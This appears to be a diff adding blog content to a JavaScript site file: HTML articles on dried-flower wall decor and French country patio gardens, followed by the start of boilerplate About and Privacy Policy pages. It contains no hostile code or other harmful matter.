+<p style="background:#f8fafc;border-left:4px solid #2563eb;padding:16px 18px;border-radius:10px;margin:22px 0;color:#1e293b;"><strong>Important:</strong> Before attaching anything permanently, arrange your pieces on the floor first. Take a quick photo of the layout, then use it as a guide when placing items on the wall.</p>
+
+<div style="background:#f1f5f9;border:1px solid #dbe4ee;border-radius:12px;padding:18px 20px;margin:28px 0;">
+  <h3 style="margin-top:0;margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Expert Insight</h3>
+  <p style="margin:0;color:#334155;">The secret to a polished botanical gallery wall is contrast. Pair delicate stems with solid frames, soft flowers with clean lines, and romantic details with practical storage nearby. This contrast keeps the design from looking overly sweet and helps it feel like a real, functional part of the room.</p>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Best Flowers and Greenery for Long-Lasting Decor</h2>
+
+<p>Not every flower dries beautifully, but many common varieties preserve well and look lovely on a wall. The best dried flowers hold their shape, maintain soft color, and do not shed too easily.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Reliable Dried Flower Choices</h3>
+
+<ul>
+  <li><strong>Lavender:</strong> Fragrant, classic, and perfect for cottagecore decor.</li>
+  <li><strong>Baby’s breath:</strong> Light, airy, and ideal for filling small gaps.</li>
+  <li><strong>Strawflowers:</strong> Colorful, sturdy, and excellent for texture.</li>
+  <li><strong>Statice:</strong> Long-lasting and available in soft purple, yellow, white, and pink tones.</li>
+  <li><strong>Roses:</strong> Romantic and beautiful when dried carefully.</li>
+  <li><strong>Eucalyptus:</strong> Elegant greenery with a soft silvery look.</li>
+  <li><strong>Wheat or grasses:</strong> Great for adding height and rustic charm.</li>
+</ul>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">How to Dry Flowers for Wall Display</h3>
+
+<p>The easiest method is air drying. Remove excess leaves, gather stems into small bundles, tie them with string, and hang them upside down in a dry, dark, well-ventilated place. After two to three weeks, most flowers will be ready to display.</p>
+
+<p>Keep dried flowers out of humid rooms and direct sunlight. Moisture can cause damage, while harsh sun can fade the petals too quickly. A bedroom, hallway, studio, or reading corner is usually a better choice than a bathroom or steamy kitchen.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Styling Dried Flowers With Furniture and Accessories</h2>
+
+<p>A dried flower wall becomes even more beautiful when the surrounding furniture supports the same mood. Natural wood, woven baskets, soft textiles, ceramic bowls, old books, and vintage-inspired storage pieces can make the entire corner feel complete.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Use Natural Wood and Woven Texture</h3>
+
+<p>Wood frames, rattan baskets, bamboo accents, and woven storage bins pair naturally with dried flowers. These materials echo the organic quality of the stems and help the room feel grounded. A small cabinet or shelf beneath the wall can become part of the composition, especially when styled with books, photos, or small floral arrangements.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Add Soft Lighting</h3>
+
+<p>Warm light makes dried flowers look especially beautiful. Afternoon sunlight, a small table lamp, fairy lights, or a shaded wall sconce can enhance the texture of petals and cast gentle shadows. Lighting is what turns a simple display into a cozy atmosphere.</p>
+
+<p style="background:#f8fafc;border-left:4px solid #2563eb;padding:16px 18px;border-radius:10px;margin:22px 0;color:#1e293b;"><strong>Important:</strong> Dried flower wall decor looks best when it feels connected to the rest of the room. Repeat natural materials nearby, such as wood, paper, linen, wicker, and ceramics, so the wall does not feel isolated.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">DIY Ideas for a Cozy Cottagecore Flower Wall</h2>
+
+<p>One of the best parts of this decorating idea is that it is easy to personalize. You can use flowers from your garden, a saved bouquet, thrifted frames, handmade sketches, postcards, or small notes. The more personal the pieces are, the more meaningful the wall becomes.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Create Paper-Wrapped Bouquets</h3>
+
+<p>Wrap dried flowers in brown kraft paper, parchment-style paper, or handmade paper, then tie the bundle with ribbon or twine. Paper-wrapped bouquets look sweet and intentional, almost like little gifts displayed on the wall.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Frame Simple Botanical Sketches</h3>
+
+<p>You do not need expensive artwork. Minimal flower line drawings, pressed flower compositions, or printable botanical illustrations can look beautiful in simple wood frames. Keep the art light and airy so it does not compete with the real flowers.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Add a Mini To-Do List or Calendar</h3>
+
+<p>A small paper calendar or to-do note adds functionality and charm. It makes the wall feel like part of daily life, not just decoration. This is especially useful in a creative workspace, home office, or study corner.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Where This Decor Style Works Best</h2>
+
+<p>Dried flower wall decor is flexible and can work in many rooms. It is especially effective in spaces where you want calm, creativity, and comfort.</p>
+
+<h4 style="font-size:20px;line-height:1.4;margin:22px 0 12px;color:#334155;font-weight:700;background:#f8fafc;padding:10px 14px;border-radius:8px;">Bedroom</h4>
+
+<p>In a bedroom, dried flowers create a romantic and restful focal point. Place them above a dresser, beside a vanity, or near a reading chair for a soft decorative moment.</p>
+
+<h4 style="font-size:20px;line-height:1.4;margin:22px 0 12px;color:#334155;font-weight:700;background:#f8fafc;padding:10px 14px;border-radius:8px;">Home Office or Creative Studio</h4>
+
+<p>In a workspace, a botanical wall can make the area feel inspiring rather than purely practical. Pair flowers with notes, calendars, sketches, or motivational lettering for a creative productivity corner.</p>
+
+<h4 style="font-size:20px;line-height:1.4;margin:22px 0 12px;color:#334155;font-weight:700;background:#f8fafc;padding:10px 14px;border-radius:8px;">Reading Nook</h4>
+
+<p>A cozy reading nook is a natural fit for this style. Add dried flowers above a small bookshelf, combine them with framed art, and use warm lighting to make the corner feel inviting.</p>
+
+<h4 style="font-size:20px;line-height:1.4;margin:22px 0 12px;color:#334155;font-weight:700;background:#f8fafc;padding:10px 14px;border-radius:8px;">Entryway</h4>
+
+<p>An entryway dried flower wall can make your home feel welcoming from the moment someone walks in. Use sturdy flowers and minimal pieces so the area stays neat and easy to maintain.</p>
+
+<div style="background:#f8fafc;border:1px solid #dbe4ee;border-radius:12px;padding:18px 20px;margin:30px 0;">
+  <h3 style="margin-top:0;margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">At a Glance</h3>
+  <ul style="margin:0;padding-left:20px;">
+    <li>Use dried bouquets as the main decorative feature.</li>
+    <li>Balance organic flowers with framed botanical prints.</li>
+    <li>Choose warm neutrals and muted floral colors.</li>
+    <li>Add natural textures like wood, wicker, paper, and linen.</li>
+    <li>Keep spacing relaxed so the wall feels airy and intentional.</li>
+  </ul>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Conclusion: Embrace the Little Things With Botanical Wall Decor</h2>
+
+<p>Dried flower wall decor is more than a pretty trend. It is a gentle way to bring nature, memory, and handmade beauty into your home. With hanging bouquets, botanical prints, soft colors, and meaningful details, even a small corner can become a peaceful space that feels warm and personal.</p>
+
+<p>Whether you love cottagecore decor, vintage-inspired interiors, natural textures, or simply want a creative way to preserve flowers, this style offers endless possibilities. Start with a few dried stems, add a favorite frame, choose a meaningful quote, and let the wall grow over time. The finished look does not need to be perfect. In fact, its charm comes from the delicate, imperfect beauty of real flowers and the quiet reminder to slow down and appreciate the little things.</p>
+
+<div style="margin-top:28px;">
+  <h3 style="margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Tags</h3>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Dried Flower Wall</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Cottagecore Decor</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Botanical Gallery Wall</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">DIY Wall Decor</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Cozy Room Ideas</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Natural Home Decor</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Floral Home Styling</span>
+</div>
+
+                `
+            },
+            {
+                id: 'Cozy-Room-Decor-Ideas-Aesthetic',
+                title: '19 Lovely French Country Patio Garden Ideas for a Charming Cottage Garden Retreat',
+                date: 'March 13, 2026',
+                // 👇 Change this to point to your local assets folder
+                image: './assets/Cozy Room Decor Ideas Aesthetic .png',
+                excerpt: "Transform your outdoor space into a charming oasis with these 19 lovely French country patio garden ideas! ✨ Whether you're dreaming of rustic décor or vibrant blooms, these inspirations will help you create the perfect cottage garden retreat.",
+                content: `
+                <p>A French country patio garden is the kind of outdoor space that feels instantly welcoming. It blends rustic stone, climbing greenery, soft flowering plants, vintage-inspired furniture, and relaxed elegance into a setting that looks beautifully lived-in. Instead of chasing perfection, this garden style celebrates warmth, age, texture, and romance.</p>
+
+<p>Picture a shaded patio framed by weathered stone walls, a vine-covered pergola, wrought iron chairs, terracotta pots, lavender, roses, hydrangeas, and a small bistro table ready for morning coffee. That is the heart of French country garden design. It is practical, pretty, and deeply atmospheric, making even a modest outdoor corner feel like a quiet countryside retreat.</p>
+
+<div style="background:#f8fafc;border:1px solid #dbe4ee;border-radius:12px;padding:18px 20px;margin:24px 0;">
+  <h3 style="margin-top:0;margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Key Takeaways</h3>
+  <ul style="margin:0;padding-left:20px;">
+    <li>French country patio gardens combine rustic materials, romantic flowers, and relaxed outdoor living.</li>
+    <li>Stone paving, aged walls, terracotta pots, and wrought iron furniture create an authentic countryside feel.</li>
+    <li>Climbing roses, lavender, hydrangeas, and trailing vines are ideal plants for this look.</li>
+    <li>A pergola or overhead greenery adds shade, structure, and old-world charm.</li>
+    <li>The best designs feel layered, natural, and slightly imperfect rather than overly polished.</li>
+  </ul>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">What Defines a French Country Patio Garden?</h2>
+
+<p>French country patio garden design is rooted in the charm of rural homes, especially those with stone courtyards, climbing vines, and flower-filled corners. It is not sleek or minimal. Instead, it feels collected over time, with natural materials and graceful details working together in a calm, romantic way.</p>
+
+<p>The style often includes weathered textures, soft colors, fragrant herbs, blooming shrubs, and outdoor furniture that looks elegant but comfortable. A French country patio is meant to be used. It is a place for slow breakfasts, afternoon tea, gardening breaks, reading, entertaining friends, and enjoying warm evenings outdoors.</p>
+
+<p style="background:#f8fafc;border-left:4px solid #2563eb;padding:16px 18px;border-radius:10px;margin:22px 0;color:#1e293b;"><strong>Important:</strong> The most convincing French country patios do not rely on one decorative feature. They work because stone, iron, flowers, vines, pottery, and furniture all support the same rustic yet refined atmosphere.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Start With Rustic Stone and Natural Surfaces</h2>
+
+<p>Stone is one of the strongest visual foundations for a French country patio. Aged stone walls, irregular paving, gravel paths, and limestone-toned surfaces instantly create a sense of history. Even if your home does not have old stone architecture, you can still borrow the feeling through carefully chosen materials.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Use Stone Pavers for Timeless Character</h3>
+
+<p>Large stone pavers create a beautiful base for a patio garden. They look natural, durable, and charming underfoot. Irregular edges and subtle color variation make the space feel less manufactured. If real stone is not practical, concrete pavers in warm gray, beige, or limestone tones can offer a similar effect.</p>
+
+<p>A little moss between stones or a slightly uneven layout can actually add character. French country design does not need everything to look brand new. The appeal comes from texture and age.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Add Gravel for Casual Elegance</h3>
+
+<p>Pea gravel is another classic choice. It is affordable, drains well, and creates a relaxed courtyard feeling. Gravel works beautifully around potted plants, bistro seating, raised beds, and pathways. The soft crunch underfoot adds to the sensory charm of the garden.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Create Shade With a Pergola or Climbing Vines</h2>
+
+<p>A vine-covered pergola is one of the most memorable features in a French country patio garden. It creates height, shade, romance, and a feeling of enclosure. It also helps define the patio as an outdoor room rather than just a paved area.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Best Climbing Plants for a French Country Look</h3>
+
+<p>Choose climbing plants that soften hard surfaces and bring seasonal beauty. Grapevines, climbing roses, wisteria, jasmine, clematis, and honeysuckle can all suit the style. Grapevines bring a rustic countryside feeling, while roses add romance and color.</p>
+
+<p>For a patio dining area, overhead greenery also makes the space feel cooler and more intimate. Filtered sunlight through leaves creates a dreamy atmosphere that is difficult to achieve with furniture alone.</p>
+
+<p style="background:#fff7ed;border:1px solid #fed7aa;padding:16px 18px;border-radius:10px;margin:22px 0;color:#9a3412;"><strong>Pro Tip:</strong> If your patio is small, use a narrow wall trellis instead of a full pergola. You can still achieve the climbing garden effect without overwhelming the space.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Choose Wrought Iron Furniture for Classic Charm</h2>
+
+<p>Wrought iron furniture is a signature element of French country patio decor. Its curved lines, slim profile, and vintage feel make it perfect for a garden setting. A small round bistro table with two chairs is especially charming because it suggests simple outdoor living: coffee in the morning, flowers on the table, and a quiet place to pause.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Why Bistro Seating Works So Well</h3>
+
+<p>A bistro set does not require much space, yet it makes the patio feel intentional. It turns a garden corner into a destination. Black or dark bronze metal furniture contrasts beautifully with pale stone, greenery, and soft flowers.</p>
+
+<p>For comfort, add neutral cushions in linen, cotton, or outdoor fabric. Cream, beige, taupe, faded blue, and soft gray all work well. The cushions should feel inviting without looking overly modern.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Mix Practicality With Romance</h3>
+
+<p>French country style is beautiful, but it should still feel usable. Choose furniture that can handle outdoor conditions. Powder-coated metal, treated wood, and weather-resistant cushions are practical options. A slightly aged finish can add charm, but the pieces still need to be sturdy and comfortable.</p>
+
+<div style="background:#f1f5f9;border:1px solid #dbe4ee;border-radius:12px;padding:18px 20px;margin:28px 0;">
+  <h3 style="margin-top:0;margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Expert Insight</h3>
+  <p style="margin:0;color:#334155;">The easiest way to make a patio feel French country is to combine one structured seating area with abundant planting. The furniture gives the space purpose, while flowers and vines make it feel romantic, natural, and established.</p>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Plant the Right Flowers for a Romantic Garden Feel</h2>
+
+<p>Flowers are essential to French country garden design. The goal is not a stiff, formal planting scheme. Instead, aim for abundance, softness, fragrance, and layers of color. Plants should look like they are spilling gently from pots, climbing along walls, and blooming around the patio edges.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Roses for Soft Romance</h3>
+
+<p>Roses are a natural choice for a French country patio. Climbing roses can frame walls, windows, or pergolas, while shrub roses can fill large pots or garden beds. Soft pink, cream, peach, and white roses create a gentle, romantic palette.</p>
+
+<p>For a more relaxed look, choose varieties with full, old-fashioned blooms. The goal is a romantic garden feeling rather than a formal rose garden.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Lavender for Fragrance and Color</h3>
+
+<p>Lavender is one of the most iconic plants for this style. It brings fragrance, silvery foliage, and soft purple blooms. It works well in terracotta pots, along patio edges, beside seating areas, or near pathways where the scent can be enjoyed.</p>
+
+<p>Lavender also pairs beautifully with stone, iron, roses, and herbs. It gives the patio a relaxed Provençal feeling without needing a large garden.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Hydrangeas for Lush Volume</h3>
+
+<p>Hydrangeas add fullness and softness. Their rounded flower heads contrast beautifully with narrow lavender spikes and climbing rose stems. White, pale green, blush, or blue hydrangeas can work depending on the rest of your color palette.</p>
+
+<p>Place hydrangeas in large pots, wooden planters, or garden beds near walls and seating areas. They help create that abundant, overflowing look associated with cottage and country gardens.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Use Terracotta Pots and Weathered Planters</h2>
+
+<p>Containers are a major part of the French country patio look. Terracotta pots, aged clay planters, wooden boxes, stone urns, and galvanized tubs all bring texture and character. They also make the style accessible because you can create a lush garden even without large planting beds.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Why Terracotta Is a Perfect Choice</h3>
+
+<p>Terracotta has a warm, earthy color that looks beautiful against green foliage and pale stone. Over time, it develops natural aging, which only adds to its charm. Use different pot sizes to create a layered look.</p>
+
+<p>Large pots can hold hydrangeas, roses, small trees, or lavender. Smaller pots can hold herbs, geraniums, thyme, rosemary, or seasonal flowers.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Group Pots for a Fuller Garden Effect</h3>
+
+<p>Instead of spacing containers evenly, group them in clusters. Place a tall pot behind a medium one, then add a smaller herb pot in front. This creates depth and makes the patio feel more abundant.</p>
+
+<p style="background:#f8fafc;border-left:4px solid #2563eb;padding:16px 18px;border-radius:10px;margin:22px 0;color:#1e293b;"><strong>Important:</strong> The French country garden look depends on layering. A single pot can look decorative, but a thoughtful cluster of pots feels lush, established, and natural.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Add a Water Feature for Old-World Atmosphere</h2>
+
+<p>A small wall fountain or stone water feature can make a patio feel especially peaceful. The sound of trickling water brings movement and calm, while the aged surface of a fountain fits naturally with French country design.</p>
+
+<p>You do not need a large fountain to create the effect. A compact wall-mounted fountain, tabletop water bowl, or small stone basin can add charm without taking over the patio.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Where to Place a Fountain</h3>
+
+<p>A fountain works well against a wall, near a seating area, or at the end of a garden path. It can become a focal point, especially when surrounded by potted plants and climbing greenery. Choose materials like stone, concrete, aged metal, or ceramic for a traditional look.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Color Palette Ideas for a French Country Patio</h2>
+
+<p>The French country palette is soft, natural, and sun-warmed. It usually avoids harsh colors and glossy finishes. Think of shades that look beautiful beside stone, greenery, and aged metal.</p>
+
+<h4 style="font-size:20px;line-height:1.4;margin:22px 0 12px;color:#334155;font-weight:700;background:#f8fafc;padding:10px 14px;border-radius:8px;">Classic Neutral Palette</h4>
+
+<p>Use cream, beige, warm gray, stone, black iron, and terracotta. This creates a timeless base that allows plants and flowers to shine.</p>
+
+<h4 style="font-size:20px;line-height:1.4;margin:22px 0 12px;color:#334155;font-weight:700;background:#f8fafc;padding:10px 14px;border-radius:8px;">Soft Floral Palette</h4>
+
+<p>Pair blush pink, ivory, lavender, sage green, and pale peach for a romantic cottage-style patio. This works especially well with roses, hydrangeas, and flowering vines.</p>
+
+<h4 style="font-size:20px;line-height:1.4;margin:22px 0 12px;color:#334155;font-weight:700;background:#f8fafc;padding:10px 14px;border-radius:8px;">Provençal-Inspired Palette</h4>
+
+<p>Use lavender purple, olive green, warm stone, clay, and faded blue for a look inspired by southern France. This palette feels sunny, relaxed, and fragrant.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Small Patio Ideas With French Country Charm</h2>
+
+<p>You do not need a large courtyard to create this look. A small patio, balcony, side yard, or garden corner can still feel like a French country retreat with the right choices.</p>
+
+<ol>
+  <li><strong>Choose a small bistro set:</strong> A round table and two chairs create an instant café garden feeling.</li>
+  <li><strong>Use vertical planting:</strong> Add climbing roses, trellises, wall planters, or hanging baskets.</li>
+  <li><strong>Keep the color palette soft:</strong> Warm neutrals and muted flowers make a small space feel calm.</li>
+  <li><strong>Cluster containers:</strong> Group terracotta pots in corners to create a lush effect.</li>
+  <li><strong>Add one focal point:</strong> A fountain, lantern, large planter, or arched trellis can anchor the design.</li>
+</ol>
+
+<p style="background:#fff7ed;border:1px solid #fed7aa;padding:16px 18px;border-radius:10px;margin:22px 0;color:#9a3412;"><strong>Pro Tip:</strong> In a small patio garden, choose fewer materials and repeat them. For example, use black iron furniture, terracotta pots, and cream flowers throughout. Repetition makes the space feel larger and more cohesive.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Finishing Touches That Complete the Look</h2>
+
+<p>The final details make a French country patio feel personal. These accents should look useful, charming, and relaxed rather than overly styled.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Lanterns and Candlelight</h3>
+
+<p>Outdoor lanterns are perfect for evening atmosphere. Choose metal, glass, or weathered wood styles. Place them on the table, along steps, or near planters. Candlelight adds warmth and makes the patio feel magical at dusk.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Vintage Garden Accessories</h3>
+
+<p>Look for watering cans, old clay pots, woven baskets, antique-style plant markers, and rustic trays. These pieces add authenticity and help the patio feel collected rather than newly decorated all at once.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Tabletop Flowers</h3>
+
+<p>A simple vase of garden roses, lavender, or hydrangeas on the table can tie the whole patio together. It is a small touch, but it makes the seating area feel ready to enjoy.</p>
+
+<div style="background:#f8fafc;border:1px solid #dbe4ee;border-radius:12px;padding:18px 20px;margin:30px 0;">
+  <h3 style="margin-top:0;margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">At a Glance</h3>
+  <ul style="margin:0;padding-left:20px;">
+    <li>Use stone, gravel, terracotta, iron, and wood for authentic rustic texture.</li>
+    <li>Plant roses, lavender, hydrangeas, vines, herbs, and soft seasonal blooms.</li>
+    <li>Add a pergola, trellis, or climbing greenery to create height and shade.</li>
+    <li>Choose a bistro table and chairs for relaxed outdoor living.</li>
+    <li>Finish with lanterns, vintage accents, and simple tabletop flowers.</li>
+  </ul>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Conclusion: Bring French Country Beauty to Your Patio</h2>
+
+<p>A French country patio garden is all about creating a space that feels graceful, comfortable, and connected to nature. With stone paving, climbing vines, romantic flowers, terracotta pots, wrought iron furniture, and soft outdoor lighting, you can turn a simple patio into a charming garden retreat.</p>
+
+<p>The style works because it feels both elegant and approachable. It does not require perfect symmetry or expensive landscaping. Instead, it invites you to layer natural textures, choose beautiful plants, and create an outdoor corner that feels calm, welcoming, and full of life.</p>
+
+<p>Whether you have a large courtyard or a tiny patio, French country garden ideas can help you design a space that feels timeless. Start with one cozy seating area, add a few pots of lavender or roses, introduce weathered materials, and let the garden grow more beautiful with every season.</p>
+
+<div style="margin-top:28px;">
+  <h3 style="margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Tags</h3>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">French Country Patio</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Patio Garden Ideas</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Cottage Garden Decor</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Outdoor Living</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Wrought Iron Furniture</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Lavender Garden</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Rustic Garden Design</span>
+</div>
+
+                `
+            }
+        ];
+
+        // Static Legal Pages (Required for AdSense & Pinterest)
+        const pages = {
+            'about': {
+                title: 'About Us',
+                content: `
+                    <p>Welcome to <strong>My Awesome Blog</strong>!</p>
+                    <p>Our mission is to create a positive, inspiring, and safe space on the internet where we share thoughts, stories, and ideas about web development, creative hobbies, and daily life.</p>
+                    <p>Whether you are here to learn how to code, find creative inspiration, or just read some fun stories, we are glad you stopped by. We strive to provide high-quality, family-friendly content that sparks creativity and learning.</p>
+                    <p>Thank you for being part of our community!</p>
+                `
+            },
+            'privacy': {
+                title: 'Privacy Policy',
+                content: `
+                    <p><strong>Last updated: May 2026</strong></p>
+                    <p>At My Awesome Blog, one of our main priorities is the privacy of our visitors. This Privacy Policy document contains types of information that is collected and recorded by us and how we use it.</p>
+                    
+                    <h3>Log Files</h3>
+                    <p>We follow a standard procedure of using log files. The information collected includes internet protocol (IP) addresses, browser type, Internet Service Provider (ISP), date and time stamp, referring/exit pages, and possibly the number of clicks. These are not linked to any information that is personally identifiable. The purpose of the information is for analyzing trends and administering the site.</p>
+
+                    <h3>Cookies and Web Beacons</h3>
+                    <p>Like any other website, we use "cookies". These cookies are used to store information including visitors' preferences, and the pages on the website that the visitor accessed or visited. The information is used to optimize the users' experience by customizing our web page content based on visitors' browser type and/or other information.</p>
+
+                    <h3>Google AdSense & Third-Party Privacy Policies</h3>
+                    <p>Third-party ad servers or ad networks use technologies like cookies, JavaScript, or Web Beacons that are used in their respective advertisements and links that appear on our blog. They automatically receive your IP address when this occurs.</p>
+                    <ul>
+                        <li>Third-party vendors, including Google, use cookies to serve ads based on a user's prior visits to your website or other websites.</li>
+                        <li>Google's use of advertising cookies enables it and its partners to serve ads to your users based on their visit to your sites and/or other sites on the Internet.</li>
+                        <li>Users may opt out of personalized advertising by visiting Google's <a href="https://www.google.com/settings/ads" target="_blank" rel="noopener noreferrer">Ads Settings</a>. Alternatively, you can opt out of a third-party vendor's use of cookies for personalized advertising by visiting <a href="https://www.aboutads.info/choices/" target="_blank" rel="noopener noreferrer">www.aboutads.info</a>.</li>
+                    </ul>
+
+                    <h3>Pinterest and Social Media</h3>
